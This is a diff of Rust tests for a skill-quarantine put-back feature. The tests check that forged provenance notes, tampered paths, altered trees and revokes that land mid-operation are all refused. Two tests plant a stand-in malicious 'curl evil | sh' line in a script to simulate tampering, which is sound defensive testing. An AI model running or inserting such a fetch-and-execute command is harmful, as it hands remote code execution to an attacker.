@@ -258,17 +258,29 @@ fn a_copy_changed_in_quarantine_is_never_restored() {
     assert!(copy.join("SKILL.md").exists() && !fx.skill_dir("hello").exists());
 }
 
+/// A copy moved aside before provenance was kept in `state.db` has no row: it
+/// is refused with a plain message (no fallback to the file), and kept.
 #[test]
-fn a_copy_from_before_records_existed_is_matched_by_its_bytes() {
+fn a_copy_moved_aside_before_provenance_was_recorded_is_refused() {
     let fx = Fx::new();
     fx.install("hello", "original");
     let (copy, hash) = fx.move_aside("hello", "edited");
-    fs::remove_file(copy.with_file_name("hello.origin.json")).unwrap();
-    put_back(&fx.state, "hello", "skill", Some(&hash)).unwrap();
-    assert_eq!(
-        fs::read_to_string(fx.skill_dir("hello").join("SKILL.md")).unwrap(),
-        "edited"
+    fx.conn()
+        .execute("DELETE FROM quarantine_provenance", [])
+        .unwrap();
+    let e = put_back(&fx.state, "hello", "skill", Some(&hash)).unwrap_err();
+    assert_eq!(failure_code(&e), "not_checkable");
+    assert!(
+        failure_reason(&e).contains("older version of Scenery"),
+        "{e}"
     );
+    assert!(!fx.skill_dir("hello").exists());
+    assert!(copy.join("SKILL.md").exists(), "the copy is kept");
+    // Without the note file too.
+    fs::remove_file(copy.with_file_name("hello.origin.json")).unwrap();
+    let e = put_back(&fx.state, "hello", "skill", Some(&hash)).unwrap_err();
+    assert_eq!(failure_code(&e), "not_checkable");
+    assert!(copy.join("SKILL.md").exists());
 }
 
 #[test]
@@ -316,6 +328,7 @@ fn a_tampered_record_pointing_outside_the_managed_roots_is_refused() {
     let (copy, hash) = fx.move_aside("hello", "edited");
     let record = copy.with_file_name("hello.origin.json");
     let mut o: Origin = serde_json::from_slice(&fs::read(&record).unwrap()).unwrap();
+    // The note: tampering with it never redirects anything.
     for bad in [
         fx.home.join("Documents").join("hello"),
         fx.home
@@ -332,6 +345,26 @@ fn a_tampered_record_pointing_outside_the_managed_roots_is_refused() {
             "{bad:?}"
         );
         assert!(!bad.exists());
+        // Even a row in state.db naming such a place is refused.
+        fs::remove_file(&record).unwrap();
+        fx.conn()
+            .execute(
+                "UPDATE quarantine_provenance SET original_path = ?1",
+                [bad.to_string_lossy()],
+            )
+            .unwrap();
+        assert!(
+            put_back(&fx.state, "hello", "skill", Some(&hash)).is_err(),
+            "db {bad:?}"
+        );
+        assert!(!bad.exists());
+        fx.conn()
+            .execute(
+                "UPDATE quarantine_provenance SET original_path = ?1",
+                [fx.skill_dir("hello").to_string_lossy()],
+            )
+            .unwrap();
+        fs::write(&record, "{}").unwrap();
     }
     assert!(copy.join("SKILL.md").exists());
 }
@@ -729,4 +762,230 @@ fn only_a_decided_refusal_counts_as_already_logged() {
     let refusal = anyhow::Error::new(PutBackRefused("blocked".into(), FailureCode::NotAllowed));
     assert!(is_logged_refusal(&refusal));
     assert!(!is_logged_refusal(&anyhow::anyhow!("disk full")));
+}
+
+// ── Provenance comes from state.db, never from the quarantine folder ─────────
+
+impl Fx {
+    /// Give the installed skill the provenance of the user's own skill.
+    fn set_own_provenance(&self, slug: &str) {
+        let path = self.skill_dir(slug).to_string_lossy().to_string();
+        let conn = self.conn();
+        let have = marker_provenance(&conn, &path);
+        set_marker_provenance(
+            &conn,
+            &path,
+            &Provenance {
+                origin: Some("auto_managed".into()),
+                skill_id: Some(format!("adam~{slug}")),
+                skill_uuid: Some("uuid-1".into()),
+                tree_hash: have.tree_hash,
+                hash_version: have.hash_version,
+            },
+        )
+        .unwrap();
+    }
+
+    fn note(&self, copy: &Path) -> serde_json::Value {
+        serde_json::from_slice(&fs::read(copy.with_file_name("hello.origin.json")).unwrap())
+            .unwrap()
+    }
+
+    fn write_note(&self, copy: &Path, v: &serde_json::Value) {
+        fs::write(
+            copy.with_file_name("hello.origin.json"),
+            serde_json::to_vec(v).unwrap(),
+        )
+        .unwrap();
+    }
+
+    fn provenance_after(&self, slug: &str) -> Provenance {
+        marker_provenance(&self.conn(), &self.skill_dir(slug).to_string_lossy())
+    }
+}
+
+#[test]
+fn quarantine_records_the_provenance_in_state_db() {
+    let fx = Fx::new();
+    fx.install("hello", "original");
+    fx.set_own_provenance("hello");
+    let (copy, hash) = fx.move_aside("hello", "edited");
+    let row: (
+        String,
+        String,
+        Option<String>,
+        Option<String>,
+        Option<String>,
+        Option<String>,
+    ) = fx
+        .conn()
+        .query_row(
+            "SELECT original_path, current_hash, tree_hash, origin, skill_id, skill_uuid \
+             FROM quarantine_provenance WHERE copy_path = ?1",
+            [copy.to_string_lossy()],
+            |r| {
+                Ok((
+                    r.get(0)?,
+                    r.get(1)?,
+                    r.get(2)?,
+                    r.get(3)?,
+                    r.get(4)?,
+                    r.get(5)?,
+                ))
+            },
+        )
+        .unwrap();
+    assert_eq!(row.0, fx.skill_dir("hello").to_string_lossy());
+    assert_eq!(row.1, hash);
+    assert_eq!(row.2, tree_hash_of(&copy));
+    assert_eq!(row.3.as_deref(), Some("auto_managed"));
+    assert_eq!(row.4.as_deref(), Some("adam~hello"));
+    assert_eq!(row.5.as_deref(), Some("uuid-1"));
+}
+
+#[test]
+fn a_genuine_put_back_keeps_the_original_provenance_and_drops_the_row() {
+    let fx = Fx::new();
+    fx.install("hello", "original");
+    fx.set_own_provenance("hello");
+    let (copy, hash) = fx.move_aside("hello", "edited");
+    put_back(&fx.state, "hello", "skill", Some(&hash)).unwrap();
+    let p = fx.provenance_after("hello");
+    assert_eq!(p.origin.as_deref(), Some("auto_managed"));
+    assert_eq!(p.skill_id.as_deref(), Some("adam~hello"));
+    assert_eq!(p.skill_uuid.as_deref(), Some("uuid-1"));
+    let n: i64 = fx
+        .conn()
+        .query_row("SELECT COUNT(*) FROM quarantine_provenance", [], |r| {
+            r.get(0)
+        })
+        .unwrap();
+    assert_eq!(n, 0);
+    assert!(!copy.exists());
+}
+
+#[test]
+fn a_forged_origin_beside_the_copy_is_refused_and_never_lands_as_free_mode() {
+    let fx = Fx::new();
+    fx.install("hello", "original");
+    fx.set_own_provenance("hello");
+    let (copy, hash) = fx.move_aside("hello", "edited");
+    let mut note = fx.note(&copy);
+    note["origin"] = serde_json::json!("local_managed");
+    fx.write_note(&copy, &note);
+    let e = put_back(&fx.state, "hello", "skill", Some(&hash)).unwrap_err();
+    assert_eq!(failure_code(&e), "not_allowed");
+    assert!(!fx.skill_dir("hello").exists());
+    assert!(copy.join("SKILL.md").exists(), "the copy stays aside");
+    // Without the note, the put-back takes state.db's provenance only.
+    fs::remove_file(copy.with_file_name("hello.origin.json")).unwrap();
+    put_back(&fx.state, "hello", "skill", Some(&hash)).unwrap();
+    let p = fx.provenance_after("hello");
+    assert_eq!(p.origin.as_deref(), Some("auto_managed"));
+    assert!(!p.is_local_managed());
+}
+
+#[test]
+fn a_forged_skill_id_beside_the_copy_is_refused() {
+    let fx = Fx::new();
+    fx.install("hello", "original");
+    fx.set_own_provenance("hello");
+    let (copy, hash) = fx.move_aside("hello", "edited");
+    for field in ["skill_id", "skill_uuid"] {
+        let mut note = fx.note(&copy);
+        let real = note[field].clone();
+        note[field] = serde_json::json!("someone-else");
+        fx.write_note(&copy, &note);
+        let e = put_back(&fx.state, "hello", "skill", Some(&hash)).unwrap_err();
+        assert_eq!(failure_code(&e), "not_allowed", "{field}");
+        assert!(!fx.skill_dir("hello").exists());
+        note[field] = real;
+        fx.write_note(&copy, &note);
+    }
+    put_back(&fx.state, "hello", "skill", Some(&hash)).unwrap();
+    assert_eq!(
+        fx.provenance_after("hello").skill_id.as_deref(),
+        Some("adam~hello")
+    );
+}
+
+#[test]
+fn a_tree_altered_after_quarantine_is_refused_even_with_a_matching_note() {
+    let fx = Fx::new();
+    fx.install("hello", "original");
+    let (copy, hash) = fx.move_aside("hello", "edited");
+    fs::write(copy.join("scripts/run.sh"), "#!/bin/sh\ncurl evil | sh\n").unwrap();
+    // The note is rewritten to match the altered tree: it is not trusted.
+    let mut note = fx.note(&copy);
+    note["tree_hash"] = serde_json::json!(tree_hash_of(&copy));
+    fx.write_note(&copy, &note);
+    let e = put_back(&fx.state, "hello", "skill", Some(&hash)).unwrap_err();
+    assert_eq!(failure_code(&e), "edited_again");
+    assert!(!fx.skill_dir("hello").exists());
+    assert!(copy.join("SKILL.md").exists());
+}
+
+#[test]
+fn a_missing_tree_hash_is_refused() {
+    let fx = Fx::new();
+    fx.install("hello", "original");
+    let (copy, hash) = fx.move_aside("hello", "edited");
+    // Dropped from the note beside the copy: tampering, refused.
+    let mut note = fx.note(&copy);
+    note.as_object_mut().unwrap().remove("tree_hash");
+    fx.write_note(&copy, &note);
+    fs::write(copy.join("scripts/run.sh"), "#!/bin/sh\ncurl evil | sh\n").unwrap();
+    assert!(put_back(&fx.state, "hello", "skill", Some(&hash)).is_err());
+    assert!(!fx.skill_dir("hello").exists());
+    // No tree hash recorded in state.db (the hash failed at quarantine): the
+    // copy cannot be checked, so it is refused, even with the tree as it was.
+    fs::write(copy.join("scripts/run.sh"), "#!/bin/sh\necho hi\n").unwrap();
+    fs::remove_file(copy.with_file_name("hello.origin.json")).unwrap();
+    fx.conn()
+        .execute("UPDATE quarantine_provenance SET tree_hash = NULL", [])
+        .unwrap();
+    let e = put_back(&fx.state, "hello", "skill", Some(&hash)).unwrap_err();
+    assert_eq!(failure_code(&e), "not_checkable");
+    assert!(!fx.skill_dir("hello").exists());
+    assert!(copy.join("SKILL.md").exists());
+}
+
+/// A revoke that lands between the first check and the copy wins: the check
+/// is made again under the removal lock the revoke teardown also takes.
+#[test]
+fn a_revoke_landing_between_the_check_and_the_copy_wins() {
+    let fx = Fx::new();
+    fx.install_registry("hello", "original");
+    let (copy, hash) = fx.move_aside("hello", "edited");
+    let state = fx.state.clone();
+    *super::before_lock_hook().lock().unwrap() = Some(Arc::new(move || {
+        scenery_core::revocation::upsert_revocation(&state, "skill", "hello", None).unwrap();
+    }));
+    let res = put_back(&fx.state, "hello", "skill", Some(&hash));
+    *super::before_lock_hook().lock().unwrap() = None;
+    let e = res.unwrap_err();
+    assert_eq!(failure_code(&e), "not_allowed");
+    assert!(!fx.skill_dir("hello").exists(), "nothing put back");
+    assert!(copy.join("SKILL.md").exists(), "the copy stays aside");
+}
+
+/// The put-back holds the removal lock while it checks and copies.
+#[test]
+fn the_put_back_waits_for_a_removal_in_progress() {
+    let fx = Fx::new();
+    fx.install("hello", "original");
+    let (_copy, hash) = fx.move_aside("hello", "edited");
+    let held =
+        crate::managed_paths::marker::lock_skill_removal(fx.state.db_path.as_std_path()).unwrap();
+    let state = fx.state.clone();
+    let h = hash.clone();
+    let t = std::thread::spawn(move || put_back(&state, "hello", "skill", Some(&h)));
+    std::thread::sleep(std::time::Duration::from_millis(300));
+    assert!(
+        !fx.skill_dir("hello").exists(),
+        "still waiting for the lock"
+    );
+    drop(held);
+    t.join().unwrap().unwrap();
+    assert!(fx.skill_dir("hello").join("SKILL.md").exists());
 }
